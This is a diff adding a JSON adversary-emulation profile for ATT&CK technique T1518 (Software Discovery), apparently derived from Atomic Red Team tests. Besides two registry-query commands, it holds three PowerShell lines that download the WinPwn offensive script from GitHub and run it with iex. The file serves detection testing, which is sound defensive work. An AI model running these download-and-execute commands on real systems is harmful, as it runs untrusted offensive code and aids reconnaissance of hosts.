@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1518",
+  "name": "T1518: Software Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1518.",
+  "technique_ids": [
+    "T1518"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1518",
+      "technique_name": "Software Discovery",
+      "name": "Find and Display Internet Explorer Browser Version",
+      "auto_generated_guid": "68981660-6670-47ee-a5fa-7e74806420a4",
+      "executor": "command_prompt",
+      "command": "reg query \"HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Internet Explorer\" /v svcVersion\n"
+    },
+    {
+      "technique_id": "T1518",
+      "technique_name": "Software Discovery",
+      "name": "Applications Installed",
+      "auto_generated_guid": "c49978f6-bd6e-4221-ad2c-9e3e30cc1e3b",
+      "executor": "powershell",
+      "command": "Get-ItemProperty HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher, InstallDate | Format-Table -Autosize\nGet-ItemProperty HKLM:\\Software\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher, InstallDate | Format-Table -Autosize\n"
+    },
+    {
+      "technique_id": "T1518",
+      "technique_name": "Software Discovery",
+      "name": "WinPwn - Dotnetsearch",
+      "auto_generated_guid": "7e79a1b6-519e-433c-ad55-3ff293667101",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nDotnetsearch -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1518",
+      "technique_name": "Software Discovery",
+      "name": "WinPwn - DotNet",
+      "auto_generated_guid": "10ba02d0-ab76-4f80-940d-451633f24c5b",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\ndotnet -consoleoutput -noninteractive"
+    },
+    {
+      "technique_id": "T1518",
+      "technique_name": "Software Discovery",
+      "name": "WinPwn - powerSQL",
+      "auto_generated_guid": "0bb64470-582a-4155-bde2-d6003a95ed34",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\npowerSQL -noninteractive -consoleoutput"
+    }
+  ]
+}
